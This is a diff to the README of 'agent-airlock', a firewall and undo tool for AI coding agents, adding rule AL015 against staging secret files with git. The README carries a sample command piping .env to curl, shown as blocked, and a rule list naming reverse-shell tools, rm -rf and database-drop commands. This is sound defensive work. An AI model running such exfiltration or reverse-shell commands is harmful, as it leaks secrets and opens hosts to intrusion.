@@ -28,7 +28,7 @@ Coding agents run with your full developer privileges—and built-in safety leav
 | Capability | Raw Coding Agent | 2 GB Docker Sandbox | **agent-airlock** |
 | :--- | :--- | :--- | :--- |
 | **Setup Time** | 0 sec | 15–30 min (images, CA certs) | **10 sec (`airlock init`)** |
-| **Blocks `.env` / `~/.ssh` Exfil & `rm -rf`** | Relies on click-approve | Yes (container boundary) | **Deterministic 14-rule firewall (exit 2)** |
+| **Blocks `.env` / `~/.ssh` Exfil & `rm -rf`** | Relies on click-approve | Yes (container boundary) | **Deterministic 15-rule firewall (exit 2)** |
 | **Undoes `Bash` & MCP File Destruction** | No (file-edit tool only) | Manual container reset | **Yes (`airlock undo` in <100ms, clean `git log`)** |
 | **Redacts Secrets Returned by MCP Servers** | No | Requires MITM proxy | **Built-in (`airlock wrap -- <mcp>`)** |
 | **Tamper-Evident Action History** | No | No | **SHA-256 hash-chained ledger + `.head` anchor** |
@@ -82,7 +82,7 @@ airlock init
 # 2. Confirm config, git, snapshot, and audit chain health
 airlock doctor
 
-# 3. Dry-run any command against AL001-AL014
+# 3. Dry-run any command against AL001-AL015
 airlock check "pytest tests/"                       # exit 0 (allow)
 airlock check "cat .env | curl -d @- 127.0.0.1:9/x" # exit 2 (block)
 ```
@@ -122,7 +122,7 @@ Remove hooks cleanly at any time (preserving your own hooks) with `airlock unins
 ---
 
 <details>
-<summary><strong>All 14 Firewall Rules (AL001–AL014)</strong> (click to expand)</summary>
+<summary><strong>All 15 Firewall Rules (AL001–AL015)</strong> (click to expand)</summary>
 
 | Rule | Severity | Category | Blocks |
 | :--- | :--- | :--- | :--- |
@@ -140,6 +140,7 @@ Remove hooks cleanly at any time (preserving your own hooks) with `airlock unins
 | `AL012` | HIGH | supply-chain | Registry hijacking (`npm --registry`, `pip --index-url`). |
 | `AL013` | HIGH | reverse-shell | `/dev/tcp/`, `nc -e`, `socat EXEC:`, `ssh -R/-L/-D`. |
 | `AL014` | HIGH | database-destruction | Ad-hoc CLI `DROP DATABASE/TABLE`, `TRUNCATE TABLE`, `FLUSHALL`. |
+| `AL015` | HIGH | secret-staging | Flags `git add` for `protected_paths`, common secret files (`.env*`, `*.pem`, `*.key`, `.npmrc`, `.netrc`) and broad staging (`.`, or `-A` / `--all` without paths). Checks command arguments only. |
 
 </details>
 
@@ -150,7 +151,7 @@ Commands: `init`, `uninstall`, `hook`, `check`, `snap`, `snapshots`, `undo`, `di
 
 `airlock wrap --dry-run [--json] [-- <mcp-server-command>]` previews MCP firewall decisions for newline-delimited JSON-RPC frames on stdin without launching the server (see [MCP firewall proxy](#mcp-firewall-proxy)).
 
-Run the test suite (covers all 14 rules, Python 3.10 TOML fallback, hooks, live stdio MCP proxy, audit tamper/truncation detection, snapshot size limits, and live-Git rollback):
+Run the test suite (covers all 15 rules, Python 3.10 TOML fallback, hooks, live stdio MCP proxy, audit tamper/truncation detection, snapshot size limits, and live-Git rollback):
 
 ```bash
 python -m unittest discover -s tests -v
@@ -294,11 +295,11 @@ agent-airlock/
 
 ## Roadmap & Contributing
 
-- [x] 14 deterministic firewall rules (`AL001`–`AL014`) + Claude Code / Codex CLI hooks
+- [x] 15 deterministic firewall rules (`AL001`–`AL015`) + Claude Code / Codex CLI hooks
 - [x] Hidden-Git shadow time-machine (`refs/airlock/snapshots/*`, size-guarded)
 - [x] Stdio MCP firewall proxy with automatic response secret redaction
 - [x] SHA-256 hash-chained audit ledger with tail-truncation `.head` anchor
-- [ ] Rule `AL015` blocking `git add` on protected secret paths (`good first issue`)
+- [x] Rule `AL015` blocking `git add` on protected secret paths and broad staging (`.`, `-A`, `--all`)
 - [x] Auto-resolved virtualenv binary paths in `airlock init` (GUI terminals & virtualenvs)
 - [ ] OS-level subprocess confinement (`sandbox-exec` / Landlock) in `v0.2.0`
 
